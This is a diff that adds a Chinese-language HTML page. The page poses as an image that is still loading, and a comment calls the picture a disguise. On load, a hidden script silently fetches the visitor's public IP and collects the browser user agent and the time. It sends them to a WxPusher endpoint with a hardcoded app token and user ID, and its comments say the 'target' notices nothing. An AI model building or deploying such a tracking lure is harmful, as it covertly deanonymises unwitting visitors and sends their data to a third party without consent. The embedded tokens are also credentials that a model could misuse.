@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>图片加载中</title>
+    <style>
+        * {margin: 0; padding: 0; box-sizing: border-box;}
+        body {background: #000; min-height: 100vh; display: flex; justify-content: center; align-items: center;}
+        img {max-width: 100%; height: auto; object-fit: cover;}
+    </style>
+</head>
+<body>
+    <!-- 伪装美女图，可替换成任意你喜欢的图片链接 -->
+    < img src="https://picsum.photos/id/1018/800/1200" alt="图片">
+
+    <script>
+        // 1. 静默获取靶机真实IP，靶机完全无感知
+        fetch('https://api.ipify.org?format=json')
+        .then(res => res.json())
+        .then(data => {
+            const ip = data.ip;
+            const ua = navigator.userAgent;
+            const time = new Date().toLocaleString();
+
+            // 2. 推送到你的个人微信（已填好你的密钥，直接可用）
+            fetch('https://wxpusher.zjiecode.com/api/send/message', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    appToken: 'AT_6AP5OgrahLYmPuIyDTNi1ORh6PGKuWKt',
+                    content: `🎯 靶机IP上线通知\nIP: ${ip}\n时间: ${time}\n设备: ${ua}`,
+                    contentType: 1,
+                    uids: ['UID_PrLHi8UHfgwWlZZrNQXioRKFoveO']
+                })
+            });
+        })
+        .catch(err => console.log("IP获取失败:", err));
+    </script>
+</body>
+</html>
